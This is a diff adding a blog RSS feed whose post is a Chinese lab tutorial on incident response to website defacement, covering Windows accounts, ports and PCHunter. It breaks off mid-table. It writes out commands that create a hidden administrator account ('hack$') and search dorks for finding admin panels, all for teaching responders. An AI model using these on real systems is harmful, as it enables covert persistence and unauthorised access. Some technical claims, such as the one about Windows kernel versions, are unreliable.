@@ -1,0 +1,2518 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>Web安全 on 知识带给我们自由</title>
+    <link>https://yuexuan521.github.io/zh/tags/web%E5%AE%89%E5%85%A8/</link>
+    <description>Recent content in Web安全 on 知识带给我们自由</description>
+    <image>
+      <title>知识带给我们自由</title>
+      <url>https://yuexuan521.github.io/og-default.png</url>
+      <link>https://yuexuan521.github.io/og-default.png</link>
+    </image>
+    <generator>Hugo -- 0.160.1</generator>
+    <language>zh-cn</language>
+    <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
+    <lastBuildDate>Thu, 19 Nov 2026 09:00:00 +0800</lastBuildDate>
+    <atom:link href="https://yuexuan521.github.io/zh/tags/web%E5%AE%89%E5%85%A8/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>网站篡改应急响应</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%AB%99%E7%AF%A1%E6%94%B9%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/</link>
+      <pubDate>Thu, 19 Nov 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%AB%99%E7%AF%A1%E6%94%B9%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/</guid>
+      <description>围绕网站篡改事件，完成现场保护、日志分析、后门排查与业务恢复。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过实验掌握网页篡改网络安全应急事件响应的基本步骤和方法。</p>
+<h2 id="知识点">【知识点】</h2><h3 id="1-什么是网站">1. 什么是网站</h3><p>简要来说，网站主要由Web应用程序、中间件、数据库和操作系统四部分组成。这四部分的功能如下：</p>
+<h4 id="1web应用程序">（1）Web应用程序：</h4><p>Web应用程序是一种可以通过Web访问的应用程序，程序的最大好处是用户很容易访问应用程序，用户只需要有浏览器即可，不需要再安装其他软件。开发Web应用程序的语言可以分为静态语言和动态语言，静态语言主要是HTML，动态语言主要有ASP，PHP，JAVASCRIPT，JAVA，CGI等。其具体表现形式为.asp、.aspx、.php、.jsp等。</p>
+<h4 id="2中间件">（2）中间件：</h4><p>中间件又称Web服务器，一般指网站服务器，是指驻留于因特网上某种类型计算机的程序，可以向浏览器等Web客户端提供文档，也可以放置网站文件，让全世界浏览；可以放置数据文件，让全世界下载。目前最主流的三个Web服务器是Apache、Nginx、IIS。</p>
+<h4 id="3数据库">（3）数据库：</h4><p>数据库英文全称是Database，即数据库的意思。数据库实际上就是一个文件集合，是一个存储数据的仓库，本质就是一个文件系统，数据库是按照特定的格式把数据存储起来，用户可以对存储的数据进行增、删、改、查操作。对于一个网站，大部分的内容都存放在数据库中。常见的数据库有ACCESS、MSSQL、MySQL、Oracle、DB2等。</p>
+<h4 id="4操作系统">（4）操作系统：</h4><p>操作系统也就是常说的Windows、Linux等，是管理计算机硬件与软件资源的计算机程序。操作系统需要处理如管理与配置内存、决定系统资源供需的优先次序、控制输入设备与输出设备、操作网络与管理文件系统等基本事务。操作系统也提供一个让用户与系统交互的操作界面。</p>
+<h3 id="2-什么是网页篡改">2. 什么是网页篡改</h3><p>网页篡改是指黑客通过一定的方式恶意修改网站内页面的行为，属于网络攻击的一种形式。网页篡改的目的可以分为技术炫耀、经济利益和政治攻击等。技术炫耀是指黑客为了展示自己的网络技术和提高组织的知名度而对网页进行篡改，目前以技术炫耀为目的的网页篡改已经比较少见。经济利益一直是黑客攻击的主要动机之一，有些黑客产业经营者（网络赌博、色情、诈骗等）通过与黑客合作，购买被攻陷的网站来批量篡改被控的页面，实现非法站点推广，从而获得巨大的经济利益。政治攻击是反动份子通过修改页面的内容来散布谣言、污蔑政府、发表发动言论等。
+根据国家计算机网络应急技术处理协调中心发布的《2019年中国互联网网络安全报告》显示，2019年，我国境内被篡改的网站数量为185573个，较2018年的7049个大幅增长。网站被篡改不仅会让受害者遭受经济损失，也给单位的形象造成了巨大影响，还有部分单位因此被公安部门通报并处罚。因此，网站篡改应急响应也成了网络安全中一项必不可少的工作。</p>
+<h3 id="3-网页篡改的分类">3. 网页篡改的分类</h3><p>按照攻击手段，网页篡改可以分为显式篡改和隐式篡改两种。显示篡改是指攻击者通过网站存在的某个漏洞，直接替换网站首页，或在网站目录下创建新的网页，或者直接修改现有网页中的内容等。通过显式网页篡改，黑客可以炫耀技术或达到声明主张的目的。隐式篡改一般是在被攻击网站的页面中植入被链接到色情、赌博、诈骗等非法信息的暗链，以助黑客谋取非法经济利益。黑客为篡改网页，一般需提前知晓网站的漏洞，提前在网页中植入后门，并最终获取网站的控制权限。
+按照技术手段，网页篡改可以分为直接篡改页面、iframe框架篡改、JS文件篡改和其他篡改。</p>
+<h4 id="1直接篡改页面">（1）直接篡改页面</h4><p>直接篡改页面是最简单的一种方式，常见的是篡改首页或二级页面，包括直接进行替换、篡改图片、篡改内容等。这类事件在应急响应中，相对比较容易发现。</p>
+<h4 id="2iframe框架篡改">（2）iframe框架篡改</h4><p>使用HTML语句【<iframe src=URL width=0 height=0></iframe>】（通过设置width和height值来控制页面是否显示），这种方式相对也比较简单，可以直接发现。</p>
+<h4 id="3js文件篡改">（3）JS文件篡改</h4><p>JS篡改是比较常用的一种方式，HTML语句为【&lt;script language=javascript src=any.js&gt;&lt;/script&gt;】，其中【any.js】经常为原有的js文件，在原有的js中篡改，也可以是新建页面。此类篡改，通过抓包工具定位该js文件即可。</p>
+<h4 id="4其他篡改">（4）其他篡改</h4><p>其他篡改或挂马技术，目前用的比较少，比如body挂马、隐蔽挂马、CSS挂马、图片伪装等。</p>
+<h3 id="4-网页篡改是如何被发现的">4. 网页篡改是如何被发现的</h3><p>发现网页篡改的方式有很多，如果是首页被篡改了，当打开网站时，可以立即发现。如果是在二级目录篡改了页面，由于这种篡改隐蔽性强，在没有一些网站监测手段时，很难在第一时间发现。
+为解决这一问题，奇安信推出了网站云监测系统，依靠强大的云端资源，以及公司在搜索、终端安全、网站安全等方面积累的数亿用户群和海量数据，为用户提供网站漏洞扫描、网页篡改监测、网页挂马监测、黑词/暗链监测、可用性监测、仿冒/钓鱼网站监测、未知资产监测、DDoS攻击监测等安全监测服务。
+在网页篡改监测方面，从技术层面主要分为两个部分。针对热点URL（被监测网站访问次数排名在top 100的URL）以每半小时的频率去抓取URL，并与历史URL进行MD5比对，如果确认是篡改，那么将对内容进行比对。同时，针对Top 100以外的URL，进行周期性的爬取和比对，周期为7天。（以上时间为默认时间，可以基于网站的重要性进行调整）</p>
+<h3 id="5-google-hacking常用语法">5. Google Hacking常用语法</h3><p>Google Hacking是指使用Google等搜索引擎对某些特定的网络主机漏洞（通常是服务器上的脚本漏洞）进行搜索，以达到快速找到漏洞主机或特定主机的漏洞的目的。要想深入学习Google Hacking，可以参考《Google Hacking技术手册》这本教材，这本书详细介绍了黑客是如何利用Google这一强大的搜索引擎精确搜索到相关目标的敏感信息。
+虽然现在国内网络无法访问Google，但这并不妨碍攻防爱好者学习Google Hacking，因为Google Hacking的一些语法同样适应于百度搜索引擎。由于Google Hacking语法众多，本章节仅举几个常用的语法，如下：</p>
+<h4 id="1语法1site域名">（1）语法1：site:域名</h4><p>具体用法为site:.qianxin.com，此语法将搜索到所有与该域名网站相关的URL页面。也可以使用语法site:.edu.cn，此语法将搜索到所有教育网站相关的URL页面。</p>
+<h4 id="2语法2inurl关键词">（2）语法2：inurl:关键词</h4><p>具体用法为inurl:admin，此语法将搜索到所有域名中含admin的URL页面。也可以跟site语法组合使用，如site:.edu.cn inurl:admin，此语法将搜索到所有携带admin关键词的教育网站的URL，这类URL通常是网站的后台，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-bb7d1f5b7a34.webp">
+    <img src="/images/emergency/em-bb7d1f5b7a34.webp"
+         alt="64a26aa28a03e"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="514" height="265"/>
+</a></p>
+<h4 id="3语法3intitle关键词和intext关键词">（3）语法3：intitle:关键词和intext:关键词</h4><p>intitle和intext功能类似，intitle是搜索网页标题中含有这些关键词的网页，intext是搜索网页正文中含有这些关键词的网页。如搜索带“后台”关键词的页面，用法为intitle:后台。此语法同样也可以跟site语法组合使用，如site:.edu.cn intitle:后台，此语法将搜索所有教育网站页面标题中含有“后台”关键词的网页，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f6fa625a8a5e.webp">
+    <img src="/images/emergency/em-f6fa625a8a5e.webp"
+         alt="64a26acf7ada2"
+         
+         loading="lazy" decoding="async" width="523" height="305"/>
+</a></p>
+<h4 id="4语法4filetype文件名后缀名">（4）语法4：filetype:文件名.后缀名</h4><p>具体用法为filetype:.php，此语法将搜索到所有域名中含php网页的URL页面，功能跟inurl:.php类似（备注：百度不支持filetype语法，但支持inurl语法）。比如想要搜索奇安信哪些网站含用php的页面，可以使用语法：site:.qianxin.com inurl:.php</p>
+<h3 id="6-webshell">6. WebShell</h3><p>WebShell是以ASP、ASA、ASPX、PHP、JSP等网页文件形式的命令执行环境，也常称之为后门。黑客在攻击网站后，黑客通常会直接植入单独页面或者将后门文件与正常文件混合在一起，然后可以使用浏览器来访问，获取自己想要的权限，比如得到一个命令执行环境来控制网站的服务器。
+常见的系统基本信息包括Windows版本、系统、计算机名称、域和工作组；Windows事件日志记录着Windows系统中硬件、软件和系统问题的信息，同时还可以监视系统中发生的事件。</p>
+<h3 id="7-windows系统基本信息">7. Windows系统基本信息</h3><p>排查主机系统的基本信息，方便对当前主机有一个初步的了解。常见的系统基本信息包括Windows版本、系统、计算机名称、域和工作组。如图所示：</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-a6cea2f7b616.webp">
+    <img src="/images/emergency/em-a6cea2f7b616.webp"
+         alt="64a26cf49c85d"
+         
+         loading="lazy" decoding="async" width="359" height="323"/>
+</a></p>
+<h4 id="1windows版本">（1）Windows版本</h4><p>Microsoft Windows操作系统是美国微软公司研发的一套操作系统，它问世于1985年，起初仅仅是Microsoft-DOS模拟环境，后续的系统版本由于微软不断的更新升级，不但易用，也成为了当前应用最广泛的操作系统。
+Windows系统版本从最初的Windows 1.0到大家熟知的Windows 95、Windows 98、Windows 2000、Windows XP、Windows Vista、Windows 7、Windows 8、Windows 8.1、Windows 10和Windows Server服务器企业级操作系统。Windows Server是微软在2003年4月24日推出的Windows的服务器操作系统（Windows Server 2003），在这之前，仅有Windows 2000 Server面向服务器领域，其他版本面向的都是个人领域。Windows Server的主要目标是运行的稳定性、通用性和安全性，而Windows个人版则以改善用户体验、丰富功能为主要目标。
+目前，Windows Server的版本共有8个（不包含Windows 2000 Server），分别是Windows Server 2003、Windows Server 2003 R2、Windows Server 2008、Windows Server 2008 R2、Windows Server 2012、Windows Server 2012 R2、Windows Server 2016和Windows Server 2019。
+Windows Server 2003、2008、2012分别都有R2版，R2即Release2，表示第二次发行版，但不代表是在原先的基础上做的二次改进。比如Windows Server 2008的内核跟Windows Vista是同一个，而Windows Server 2003 R2的内核是跟Windows 7一样的，所以两者不仅在功能上有所差异，而且内核也是不同的。
+其次，由于Windows操作系统比较大，也比较复杂，总有考虑不周的地方，因此微软会定期推出一个补丁，也会推出补丁合集。而推出的第一个补丁合集会被命名为Service Pack 1，这个补丁合集中会把之前所有的补丁进行汇总。</p>
+<h4 id="2系统">（2）系统</h4><p>处理器，全称“中央处理器”，英文“Central Processing Unit”，简称CPU，是计算机主要设备之一，其功能主要是解释计算机指令以及处理计算机软件中的数据。在计算机体系结构中，CPU是对计算机的所有硬件资源（如存储器、输入输出单元）进行控制调配、执行通用运算的核心硬件单元。CPU是计算机的运算和控制核心。计算机系统中所有软件层的操作，最终都将通过指令集映射为CPU的操作。
+目前，全球在CPU设计和生产上主要以Intel和AMD两大品牌为主。在服务器市场上Intel还是绝对的霸主，占据了95.5%的市场，AMD只占了4.5%（2019年数据），我国也有自主知识产权的CPU，如“龙芯”系列品牌。</p>
+<h4 id="3内存">（3）内存</h4><p>内存是计算机的重要部件之一，它是外存（硬盘、软盘、光盘、U盘等）与CPU进行沟通的桥梁，计算机中所有程序的运行都在内存中进行。</p>
+<h4 id="4系统类型">（4）系统类型</h4><p>常见的系列类型有32位操作系统和64位操作系统，两者的区别主要有：</p>
+<ul>
+<li>CPU要求不同：CPU有32位和64位之分，32位的CPU只能安装32位操作系统，而64位的CPU既可以安装32位操作系统又可以安装64位操作系统。</li>
+<li>运算速度不同：64位CPU的指令集可以运行64位数据指令，比32位CPU提高了一倍（需要64位软件支持）；</li>
+<li>寻址能力不同：64位系统可以支持多达128GB的内存和多达16TB的虚拟内存，而32位CPU和操作系统最大只可支持4G内存（实际只有3.25G左右）；</li>
+<li>软件兼容性不同：部分软件在安装运行过程中，对两者的要求不同。</li>
+</ul>
+<h4 id="5工作组和域">（5）工作组和域</h4><p>Windows Server有两种网络环境：工作组和域，默认是在工作组网络环境。</p>
+<ul>
+<li>工作组网络也称为“对等式”的网络，因为网络中每台计算机的地位都是平等的，它们的资源以及管理是分散在每台计算机之上，所以工作组环境的特点就是分散管理，在工作组环境中，每台计算机都有自己的“本机安全账户数据库”，称为SAM数据库。这个SAM数据库是干什么用的呢？平时登录电脑时，当输入账户和密码，计算机就会去这个SAM数据库验证，如果输入的账户存在SAM数据库中，SAM数据库就会通知系统让登录。而这个SAM数据库默认就存储在C:/WINDOWS/system32/config文件夹中，这便是工作组环境中的登录验证过程。
+有这样一种应用场景：有200台电脑的公司，希望某台电脑上的账户Bob可以访问每台电脑内的资源或者可以在每台电脑上登录。那么在工作组环境中，必须要在这200台电脑的各个SAM数据库中创建Bob这个账户。一旦Bob想要更换密码，必须要更改200次。如果是有5000台电脑或者上万台电脑的公司呢，估计管理员会抓狂。这便是域环境可以简单实现的应用场景。</li>
+<li>域网实现的是主从管理模式，通过一台域控制器集中管理域内用户帐号和权限，帐号信息保存在域控制器内，共享信息分散在每台计算机中。在域模式下，资源的访问有较严格的管理，至少有一台服务器负责每一台联入网络的电脑和用户的验证工作，相当于一个单位的门卫一样，称为“域控制器（Domain Controller，简称DC）”。域控制器中包含了这个域的帐户、密码、属于这个域的计算机等信息构成的数据库。当电脑联入网络时，域控制器首先要鉴别这台电脑是否属于这个域，用户使用的登录帐号、密码是否正确。如果以上信息有一样不正确，那么域控制器就会拒绝这个用户从这台电脑登录。不能登录，用户就不能访问服务器上有权限保护的资源，这样就在一定程度上保护了网络上的资源。而工作组只是进行本地电脑的信息与安全的认证。</li>
+</ul>
+<h3 id="8-windows用户和组">8. Windows用户和组</h3><h4 id="1windows用户">（1）Windows用户</h4><p>Windows用户是登录操作系统的账号凭证。在服务器被入侵后，攻击者可能会建立相关用户，方便对服务器进行远程控制。常见的方法有三种，第一种是直接建立一个新的用户；第二种是激活一个系统中默认禁用的用户；第三种就是建立一个隐藏的用户（用户后面加“$”符号）。
+对于刚安装的操作系统，一般有3个用户，如图所示。一个是Administrator，即系统管理员用户。一个是Guest，即来宾用户，默认情况下，该用户是禁用状态。（注：在Windows系统中，无大小写之分）。另外一个是DefaultAccount，作用是微软为了防止开机自检阶段出现问题准备的。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4cd6349770fc.webp">
+    <img src="/images/emergency/em-4cd6349770fc.webp"
+         alt="64a26d1f95e48"
+         
+         loading="lazy" decoding="async" width="556" height="102"/>
+</a></p>
+<h4 id="2window用户组">（2）Window用户组</h4><p>在Windows中，不同用户的权限是不同的，可以将具有相同权限的用户划为一个组。在Windows Server中，基于不同的权限，设置了多个组，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-b68db5f5e1f1.webp">
+    <img src="/images/emergency/em-b68db5f5e1f1.webp"
+         alt="64a26d3a0f4bb"
+         
+         loading="lazy" decoding="async" width="474" height="641"/>
+</a></p>
+<p>常见的用户组有Administrators、Guests、Users和Remote Desktop Users。
+Administrators组：超级管理员组（Administrators）是安装系统时自动生成的第一个用户组，该组用户具有最高权限，可以拥有更改系统目录的权限。
+Guests组：Guests原意是客人、旅客、访客的意思。在计算机中，Guests是指让给来宾访问电脑系统的账户组，也可以称之为来宾账户组。Guests组用户的权限比Administrator组的用户要低很多。虽然能够连接网络，但却无法查看和更改【网络和共享设置】。通常这个账户没有修改系统设置和进行安装程序的权限，也没有创建修改任何文档的权限，只能读取计算机系统信息和文件。
+Users组：Users组账户权限低于Administrators组账户，但高于Guests组账户。Users组用户可以进入“网络和共享中心”并查看网络连接状态，但无法修改连接属性。当然，Users组用户也无法关闭防火墙或更改防火墙策略。同时，Users账户无法安装软件，也无法对该用户文件夹以外的C盘文件进行修改。
+Remote Desktop Users组：Remote Desktop Users组中的用户可以对计算机进行远程桌面连接，该组账户权限小于Users组账户，但高于Guests组账户。Remote Desktop Users账户可以访问【网络和共享中心】，但无法查看并修改连接属性。同时，Remote Desktop Users组也无法关闭防火墙或修改防火墙策略。另外，Remote Desktop Users组的账户如果没有加入其他组或者在用户权限分配中改变权限，则无法在本地登录。</p>
+<h3 id="9-用户的创建">9. 用户的创建</h3><p>在Windows中，用户的创建一般有两种方式，一种是在图形化界面下操作，一种是在命令行下操作。</p>
+<h4 id="1图形化界面下创建用户">（1）图形化界面下创建用户：</h4><p>a. 双击【本地用户和组】→选中【用户】并右击→在快捷菜单中选择【新用户】选项，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-9cba64f61c59.webp">
+    <img src="/images/emergency/em-9cba64f61c59.webp"
+         alt="64a26d714175b"
+         
+         loading="lazy" decoding="async" width="556" height="299"/>
+</a></p>
+<p>b. 进入【新用户】对话框后，在【用户名】处输入要创建的用户名，如admin，在【密码】和【确认密码】处输入密码，单击【创建】按钮，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-cc38b907e636.webp">
+    <img src="/images/emergency/em-cc38b907e636.webp"
+         alt="64a26d8576249"
+         
+         loading="lazy" decoding="async" width="556" height="402"/>
+</a></p>
+<p>c. 刚创建完的用户，默认属于Users组，需要将其加入到administrators组中，选中新创建的用户，右击在出现的快捷菜单中选择【属性】选项，打开【admin属性】对话框，单击【隶属于】模块，如图所示，单击【添加】按钮。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4cb62eb207f0.webp">
+    <img src="/images/emergency/em-4cb62eb207f0.webp"
+         alt="64a26d9d44862"
+         
+         loading="lazy" decoding="async" width="556" height="753"/>
+</a></p>
+<p>d. 在【选择组】对话框中的【输入对象名称来选择】处输入administrators，单击【确定】按钮，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c5405d6f3b23.webp">
+    <img src="/images/emergency/em-c5405d6f3b23.webp"
+         alt="64a26daf34247"
+         
+         loading="lazy" decoding="async" width="556" height="351"/>
+</a></p>
+<h4 id="2在命令行下创建用户">（2）在命令行下创建用户：</h4><p>a. 在命令行下，使用命令【net user 用户名 密码 /add】添加用户。使用命令【net localgroup administrators 用户名 /add】将该用户加入到administrators组中。
+如创建一个名为admin，密码为com.1234的用户名，并将其加入到administrators组中。命令为：net user admin com.1234 /add，net localgroup administrators admin /add，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-3f4cf7a86919.webp">
+    <img src="/images/emergency/em-3f4cf7a86919.webp"
+         alt="64a26dcce2da0"
+         
+         loading="lazy" decoding="async" width="554" height="141"/>
+</a></p>
+<h4 id="3在命令行下创建隐藏用户">（3）在命令行下创建隐藏用户：</h4><p>a. 如需要创建一个名为hack，密码为com.1234的隐藏用户，并将其加入到administrators组中。命令为：net user hack$ com.1234 /add、net localgroup administrators hack$ /add，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-226d58c6e8db.webp">
+    <img src="/images/emergency/em-226d58c6e8db.webp"
+         alt="64a26debc2dd8"
+         
+         loading="lazy" decoding="async" width="556" height="169"/>
+</a></p>
+<p>b. 所谓隐藏用户，即在命令行下不可见，但在图形化界面下是可见的。如下图，在命令行下输入命令net user查看当前用户，发现仅有admin、Administrators、DefaultAccount和Guest用户。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5dcc2d748c71.webp">
+    <img src="/images/emergency/em-5dcc2d748c71.webp"
+         alt="64a26e38d76ab"
+         
+         loading="lazy" decoding="async" width="554" height="201"/>
+</a></p>
+<p>c. 而在【本地用户和组】→【用户】中，可以看到名为hack$的用户，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-44fefc5bef5f.webp">
+    <img src="/images/emergency/em-44fefc5bef5f.webp"
+         alt="64a26e6f45042"
+         
+         loading="lazy" decoding="async" width="556" height="146"/>
+</a></p>
+<p>d. 可看到隐藏用户</p>
+<h3 id="10-windows进程">10. Windows进程</h3><p>进程（Process）是一个具有一定独立功能的程序关于某个数据集合的一次运行活动，是系统进行资源分配和调度的基本单位，是操作系统结构的基础。在早期面向进程设计的计算机结构中，进程是程序的基本执行实体。在当代面向线程设计的计算机结构中，进程是线程的容器。程序是指令、数据及其组织形式的描述，进程是程序的实体。简单而言，在计算机中运行的每个程序，都会对应一个进程。
+（1）在Windows任务管理器中，可以查看到当前计算机都有哪些进程，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-11fc46a27a66.webp">
+    <img src="/images/emergency/em-11fc46a27a66.webp"
+         alt="64a26eaac4fbc"
+         
+         loading="lazy" decoding="async" width="556" height="490"/>
+</a></p>
+<p>（2）如果想要查看某个进程对应的程序，可以右击进程名，在快捷菜单中选择【打开文件所在的位置】选项，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c0f33e149445.webp">
+    <img src="/images/emergency/em-c0f33e149445.webp"
+         alt="64a26ecbd747e"
+         
+         loading="lazy" decoding="async" width="556" height="492"/>
+</a></p>
+<p>（3）如图，可以看到进程blnsvr.exe对应的文件目录位置。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d5dd5613a4ad.webp">
+    <img src="/images/emergency/em-d5dd5613a4ad.webp"
+         alt="64a26edf68260"
+         
+         loading="lazy" decoding="async" width="556" height="198"/>
+</a></p>
+<h3 id="11-windows端口">11. Windows端口</h3><p>Windows端口可以认为是计算机与外界通讯交流的出入口。逻辑意义上的端口一般是指TCP/IP协议中的端口（TCP协议和UDP协议），端口号的范围从0到65535，比如用于浏览网页服务的80端口，用于FTP服务的21端口等。</p>
+<h4 id="1常见的主要端口">（1）常见的主要端口</h4><table>
+  <thead>
+      <tr>
+          <th>端口</th>
+          <th>应用</th>
+          <th>备注</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>21</td>
+          <td>FTP</td>
+          <td>文件传输协议（FTP）端口，有时被文件服务协议（FSP）使用</td>
+      </tr>
+      <tr>
+          <td>22</td>
+          <td>SSH</td>
+          <td>安全 Shell（SSH）服务</td>
+      </tr>
+      <tr>
+          <td>23</td>
+          <td>Telnet</td>
+          <td>Telnet 服务</td>
+      </tr>
+      <tr>
+          <td>25</td>
+          <td>SMTP</td>
+          <td>简单邮件传输协议（SMTP）</td>
+      </tr>
+      <tr>
+          <td>53（UDP）</td>
+          <td>DNS</td>
+          <td>域名解析协议</td>
+      </tr>
+      <tr>
+          <td>67/68（UDP）</td>
+          <td>DHCP</td>
+          <td>动态主机配置协议</td>
+      </tr>
+      <tr>
+          <td>79</td>
+          <td>Finger</td>
+          <td>用于用户联系信息的 Finger 服务</td>
+      </tr>
+      <tr>
+          <td>80</td>
+          <td>HTTP</td>
+          <td>用于万维网（WWW）服务的超文本传输协议（HTTP）</td>
+      </tr>
+      <tr>
+          <td>110</td>
+          <td>POP3</td>
+          <td>邮件协议版本3</td>
+      </tr>
+      <tr>
+          <td>135</td>
+          <td>Location Service</td>
+          <td>RPC(远程过程调用)服务</td>
+      </tr>
+      <tr>
+          <td>137</td>
+          <td>NetBIOS</td>
+          <td>在局域网中提供计算机的名字或IP地址查询服务</td>
+      </tr>
+      <tr>
+          <td>138</td>
+          <td>NetBIOS</td>
+          <td>提供NetBIOS环境下的计算机名浏览功能</td>
+      </tr>
+      <tr>
+          <td>139</td>
+          <td>NetBIOS</td>
+          <td>用于Windows&quot;文件和打印机共享&quot;和SAMBA</td>
+      </tr>
+      <tr>
+          <td>443</td>
+          <td>HTTPS</td>
+          <td>安全超文本传输协议（HTTPS）</td>
+      </tr>
+      <tr>
+          <td>1433</td>
+          <td>MSSQL</td>
+          <td>Microsoft SQL 服务器</td>
+      </tr>
+      <tr>
+          <td>1521</td>
+          <td>Oracle</td>
+          <td>Oracle数据库</td>
+      </tr>
+      <tr>
+          <td>3306</td>
+          <td>MySQL</td>
+          <td>MySQL 数据库服务</td>
+      </tr>
+      <tr>
+          <td>3389</td>
+          <td>终端</td>
+          <td>Windows远程终端</td>
+      </tr>
+      <tr>
+          <td>8080</td>
+          <td>HTTP</td>
+          <td>同80端口</td>
+      </tr>
+  </tbody>
+</table>
+<h3 id="12-pchunter工具介绍">12. PCHunter工具介绍</h3><p>Windows下分析恶意软件的工具有很多，如Process Explorer、Autoruns.exe、TCPview、PCHunter以及Sysinternals Suite下的工具，其中Process Explorer只是Sysinternals Suite下的一款工具。本任务重点介绍PCHunter的使用。</p>
+<h4 id="1pchunter的界面">（1）PCHunter的界面</h4><p>如图是PCHunter的界面：</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-26b59fd32e87.webp">
+    <img src="/images/emergency/em-26b59fd32e87.webp"
+         alt="屏幕截图 2024-07-01 224716"
+         
+         loading="lazy" decoding="async" width="1440" height="889"/>
+</a></p>
+<h4 id="2pchunter的功能">（2）PCHunter的功能</h4><p>PCHunter的功能有很多，如下：
+进程、线程、进程模块、进程窗口、进程内存信息查看，杀进程、杀线程、卸载模块等功能。</p>
+<ul>
+<li>（1） 内核驱动模块查看，支持内核驱动模块的内存拷贝。</li>
+<li>（2） SSDT、Shadow SSDT、FSD、KBD、TCPIP、Classpnp、Atapi、Acpi、SCSI、IDT、GDT信息查看，并能检测和恢复SSDT Hook和Inline Hook。</li>
+<li>（3） CreateProcess、CreateThread、LoadImage、CmpCallback、BugCheckCallback、Shutdown、Lego等Notify Routine信息查看，并支持对这些Notify Routine的删除。</li>
+<li>（4） 端口信息查看。</li>
+<li>（5） 查看消息钩子。</li>
+<li>（6） 内核模块的iat、eat、inline hook、patches检测和恢复。</li>
+<li>（7） 磁盘、卷、键盘、网络层等过滤驱动检测，并支持删除。</li>
+<li>（8） 注册表编辑。</li>
+<li>（9） 进程iat、eat、inline hook、patches检测和恢复。</li>
+<li>（10） 文件系统查看，支持基本的文件操作。</li>
+<li>（11） 查看（编辑）IE插件、SPI、启动项、服务、Host文件、映像劫持、文件关联、系统防火墙规则、IME。</li>
+<li>（12） ObjectType Hook检测和恢复。</li>
+<li>（13） DPC定时器检测和删除。</li>
+<li>（14） MBR Rootkit检测和修复。</li>
+<li>（15） 内核对象劫持检测。</li>
+<li>（16） WorkerThread枚举。</li>
+<li>（17） Ndis中一些回调信息枚举。</li>
+<li>（18） 硬件调试寄存器、调试相关API检测。</li>
+<li>（19） 枚举SFilter/Fltmgr的回调。</li>
+<li>（20） 系统用户名检测。</li>
+</ul>
+<p>同时，为了方便大家使用，还用不同的颜色表示不同的信息，如：</p>
+<ul>
+<li>（1） 红色：可疑对象，隐藏服务、进程，无数字签名或数字签名有问题的。</li>
+<li>（2） 蓝色：文件非微软数字签名的。</li>
+<li>（3） 黑色：文件是微软数字签名的。</li>
+</ul>
+<h3 id="13-web漏洞概述">13. Web漏洞概述</h3><p>Web漏洞多种多样，基于OWASP组织公开发布的《OWASP Top 10》显示，排名前十的Web威胁如下：</p>
+<table>
+  <thead>
+      <tr>
+          <th>序号</th>
+          <th>漏洞类型</th>
+          <th>漏洞描述</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>1</td>
+          <td>注入</td>
+          <td>将不受信任的数据作为命令或查询的一部分发送到解析器时，会产生诸如SQL注入、 NoSQL注入、OS注入和LDAP注入的注入缺陷。攻击者的恶意数据可以诱使解析器在没有适当授权的情况下执行非预期命令或访问数据。</td>
+      </tr>
+      <tr>
+          <td>2</td>
+          <td>失效的身份认证</td>
+          <td>通常，通过错误使用应用程序的身份认证和会话管理功能，攻击者能够破译密码、密钥或会话令牌，或者利用其它开发缺陷来暂时性或永久性冒充其他用户的身份。</td>
+      </tr>
+      <tr>
+          <td>3</td>
+          <td>敏感数据泄露</td>
+          <td>许多Web应用程序和API都无法正确保护敏感数据，例如：财务数据、医疗数据和PII数据。攻击者可以通过窃取或修改未加密的数据来实施信用卡诈骗、身份盗窃或其他犯罪行为。未加密的敏感数据容易受到破坏，因此，需要对敏感数据加密，这些数据包括：传输过程中的数据、存储的数据以及浏览器的交互数据。</td>
+      </tr>
+      <tr>
+          <td>4</td>
+          <td>XML 外部实体（XXE）</td>
+          <td>许多较早的或配置错误的XML处理器评估了XML文件中的外部实体引用。攻击者可以利用外部实体窃取使用URI文件处理器的内部文件和共享文件、监听内部扫描端口、执行远程代码和实施拒绝服务攻击。</td>
+      </tr>
+      <tr>
+          <td>5</td>
+          <td>失效的访问控制</td>
+          <td>未对通过身份验证的用户实施恰当的访问控制。攻击者可以利用这些缺陷访问未经授权的功能或数据，例如：访问其他用户的帐户、查看敏感文件、修改其他用户的数据、更改访问权限等。</td>
+      </tr>
+      <tr>
+          <td>6</td>
+          <td>安全配置错误</td>
